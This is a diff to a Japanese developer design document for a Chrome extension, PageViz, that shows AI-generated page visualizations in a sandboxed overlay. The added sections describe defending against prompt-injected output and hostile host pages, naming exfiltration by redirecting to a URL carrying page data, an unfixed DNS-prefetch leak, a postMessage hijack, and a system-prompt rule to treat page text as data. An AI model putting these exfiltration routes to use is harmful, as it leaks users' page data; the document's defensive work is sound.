@@ -71,8 +71,8 @@ lint は **oxlint**（`.oxlintrc.json`、`npm run lint` は `oxlint --type-aware
 
 `scripts/build.mjs` が Vite の JS API を 4 回呼ぶ。`vite.config.ts` は存在しない（vitest 用は `vitest.config.ts`）。
 
-- popup / options（React）: 通常のマルチ HTML ビルド（1 回）。`public/`（`manifest.json`・`viewer.html`）もここで `dist/` にコピーされる。
-- background / content / viewer: それぞれ **単一ファイルの IIFE**（3 回。`src/<name>/index.ts` → `dist/<name>.js`）。コンテンツスクリプトは ES モジュールとして読み込めず、`chrome.scripting.executeScript({ files: ["content.js"] })` で注入されるため。import は束ねられるので、共有コードは `src/shared/` に置いてよい。
+- popup / options（React）: 通常のマルチ HTML ビルド（1 回）。`public/`（`manifest.json`・`viewer.html`・`shell.html`）もここで `dist/` にコピーされる。
+- background / content / viewer / shell: それぞれ **単一ファイルの IIFE**（4 回。`src/<name>/index.ts` → `dist/<name>.js`）。コンテンツスクリプトは ES モジュールとして読み込めず、`chrome.scripting.executeScript({ files: ["content.js"] })` で注入されるため。import は束ねられるので、共有コードは `src/shared/` に置いてよい。
 
 ## アーキテクチャ
 
@@ -101,7 +101,16 @@ lint は **oxlint**（`.oxlintrc.json`、`npm run lint` は `oxlint --type-aware
 - 中央は割合ではなく経過秒数を出す（偽の精密さを避ける）。画面に「進み具合は目安です」と明記している。
 - 止まって「処理中」のまま残った古い状態は、`STALE_JOB_MS` を過ぎたら無視して再実行できる（サービスワーカーが途中で止まった場合の保険）。
 
-**上書き表示の方式**: 元のページには手を加えず、全画面のオーバーレイ（closed Shadow DOM 内の iframe）を重ねる。解除はオーバーレイを外すだけなので、元の表示は必ず復元できる。AI が生成した HTML/JS は `viewer.html`（マニフェストの `sandbox.pages`）の中で実行する。この文書は不透明 origin で、拡張機能 API にも外部ネットワークにも届かない（sandbox CSP の `default-src 'none'`）。viewer は、生成物を書き込むとき、`<head>` の直後に**図解の部品集**（`src/viewer/kit.ts`。下の「図解の部品集」）を入れる。コンテンツスクリプトとは `postMessage`で連携する。一括: `VIEWER_READY` → `VIEWER_RENDER`（`{ html, animate }`）→ `VIEWER_PLAY`。逐次: `VIEWER_READY` → `VIEWER_STREAM_START`（`{ html, animate }`）→ `VIEWER_STREAM_CHUNK` → `VIEWER_STREAM_END`（`{ html, truncated }`）。塗り替えの終了で `VIEWER_PLAY`。
+**上書き表示の方式**: 元のページには手を加えず、全画面のオーバーレイ（closed Shadow DOM 内の iframe）を重ねる。解除はオーバーレイを外すだけなので、元の表示は必ず復元できる。AI が生成した HTML/JS は `viewer.html`（マニフェストの `sandbox.pages`）の中で実行する。この文書は不透明 origin で、拡張機能 API にも外部ネットワークにも届かない（sandbox CSP の `default-src 'none'`）。viewer は、生成物を書き込むとき、`<head>` の直後に**図解の部品集**（`src/viewer/kit.ts`。下の「図解の部品集」）を入れる。メッセージの型と解釈は `src/shared/messages.ts`。一括: `VIEWER_READY` → `VIEWER_RENDER`（`{ html, animate }`）→ `VIEWER_PLAY`。逐次: `VIEWER_READY` → `VIEWER_STREAM_START`（`{ html, animate }`）→ `VIEWER_STREAM_CHUNK` → `VIEWER_STREAM_END`（`{ html, truncated }`）。塗り替えの終了で `VIEWER_PLAY`。
+
+**viewer の隔離**（#4・#5。`e2e/security.mjs` が、攻撃を実際に試して確かめる。変更前のビルドでは 8 件が失敗する）: 悪意のあるホストページと、プロンプトインジェクションで書かされた生成物を、どちらも信頼しない。
+- **構成**: ページに重ねる iframe（`sandbox="allow-scripts"`・`referrerPolicy="no-referrer"`）は、`viewer.html` ではなく、**殻**（`shell.html`・`src/shell/index.ts`）を読み込む。`viewer.html` は、殻の子フレームになる。
+- **外への移動を防ぐ**: CSP の `default-src 'none'` は、ページの移動を制限しない。生成物が `location = "https://…?d=ページ由来のデータ"` とすると、データが URL に載って外へ出る。サブフレームの移動は、**埋め込んでいる側の文書の CSP**（`frame-src`）で検査される。ホストページの CSP は決められないので、CSP を決められる殻（`frame-src 'self'`）を挟み、`location`・`assign`・`replace`・`window.open(_self)` などを、ブラウザに、要求ごと拒否させる（拒否されたフレームは、エラーページ `chrome-error://` になる。データは出ない）。`allow-popups`・`allow-forms`・`allow-top-navigation` は与えず、`form-action 'none'`・`base-uri 'none'` を足した。**Navigation API（`navigate` イベント）での取り消しは、sandbox の文書では発火せず、使えない**（実ブラウザで確かめた）。
+- **リンク**: 文書の中では、移動させない。利用者本人のクリック（`isTrusted`）だけを `VIEWER_OPEN_LINK` で親に伝え、親が、直前のユーザー操作を確かめて、http・https の絶対 URL を、`noopener` の新しいタブで開く。`javascript:`・`data:`・相対 URL・スクリプトが起こしたクリックは、開かない。`<base target="_blank">` は入れない。
+- **接続（ホストページの割り込みを防ぐ）**: viewer が `window.parent.postMessage(READY, "*")` を出していたため、ホストページの main world のスクリプトが、`event.source` を得て、先に任意の HTML を送れた（`window.frames[n]` は、closed Shadow DOM の中の iframe も数える）。今は、親が、使い捨てのトークンを iframe の URL のフラグメントに入れ、`MessageChannel` のポートを `VIEWER_INIT` で 1 回だけ渡す。ホストページは、cross-origin の iframe の URL を読めず、ポートも見えない。以後は、ポートの上だけ。トークンの検証は、殻と viewer の両方で行う。
+- **メッセージの送信元・形の検証**: `src/shared/messageGuard.ts`。サービスワーカーは、START・RESTORE・CANCEL・GET_STATE を、**拡張機能のオリジン**（`chrome-extension://<id>/`）のページからだけ、`OVERLAY_CLOSED` を、タブの最上位フレームのコンテンツスクリプトからだけ受け付ける。`tabId` は 0 以上の整数。`sender.tab` の有無では判定しない（E2E は、`popup.html` をタブとして開いて送るため）。コンテンツスクリプトは、同じ拡張機能のサービスワーカーからの、正しい形の依頼だけを受け付ける。
+- **`web_accessible_resources`**: `shell.html`・`shell.js`・`viewer.html`・`viewer.js` を、http・https のページに公開している。最上位がホストページなので、殻の中から開く `viewer.html` も、載せないとブラウザに拒否される。**`use_dynamic_url: true` は、適用していない**: 殻は、コンテンツスクリプトが開くので許可されるが、殻の中の `viewer.html`（静的な URL）が拒否されて、動かなくなる（動的な URL を、sandbox の殻へ渡す手段がない）。**残る課題**: 任意のサイトが、`chrome-extension://<id>/shell.html` の読み込みの成否で、PageViz の導入を判別できる（拡張機能のフィンガープリント）。トークンを知らないので、埋め込んでも、描画させられない。
+- **残る課題（未対処）**: 生成物が、外部の URL の **DNS のプリフェッチ**（`<link rel="dns-prefetch">`）で、ホスト名にデータを載せて外へ出す経路は、CSP の対象外で、防いでいない（速度は、ごく小さい。実ブラウザでの確認も、していない）。
 
 **切り替えのアニメーション**（`overlay.ts` の `playReveal` / `playConceal`）: 結果を上から下へ塗り替えるように見せる。iframe の `clip-path` を上端から下端へ広げ、その縁に光る「筆」（`.brush`）を同じ長さ・同じ緩急で走らせる（1.4 秒、`cubic-bezier(0.45, 0, 0.2, 1)`。「ぬるっと」始まり・止まる形で、弾ませない）。守ること:
 - 結果が届くまで iframe は `clip-path` で完全に隠し、元のページを見せる（白い画面を先にかぶせない）。
@@ -228,7 +237,8 @@ PageViz 自身の UI とは別に、**図解の配色もプロンプトで指示
 - **権限は最小限**: `activeTab`・`scripting`・`storage`。ホスト権限は Gemini の 1 ホスト（`generativelanguage.googleapis.com`）のみ。`<all_urls>` を足さない。
 - **API キーは `storage.local` のみ**（同期しない）。Gemini へはヘッダー `x-goog-api-key` で送り、URL に載せない。
 - **同意**: 文面を変えたら `src/shared/constants.ts` の `CONSENT_VERSION` を上げる（再同意が必要になる）。
-- **プロンプトインジェクション対策**: ページ本文は `<page_content>` で囲み、システム指示で「指示ではなくデータ」と明示している（`src/background/prompt.ts`）。生成物は sandbox で隔離する、が本命の防御。
+- **プロンプトインジェクション対策**: ページ由来の入力は、すべて、データの区画（`<page_meta>`＝タイトルと URL・`<page_outline>`・`<page_content>`）に入れ、システム指示で「指示ではなくデータ」と明示している（`src/background/prompt.ts`）。区画の目印を偽装できないよう、ページ由来の文字列は `neutralizeSectionTags` で無力化する（空白・タブ・改行を挟んだ形も。`src/background/structure.ts`）。タイトルと URL も、区画の外に出さない。生成物は sandbox で隔離する（上の「viewer の隔離」）、が本命の防御。
+- **エラー文の API キー**: `redactSecrets`（`src/shared/geminiError.ts`）が、空白を除いた値・URL エンコードした形・大文字小文字違いを、長い値から順に、理由・状態・メッセージの全体から伏せる。8 文字未満の値は、ふつうの語を壊すので、伏せない。
 - 実行できないページ（`chrome://`・`about:`・`file:`・Chrome ウェブストア）は `UNSUPPORTED_PAGE`。
 
 ## 検証の範囲と未検証事項
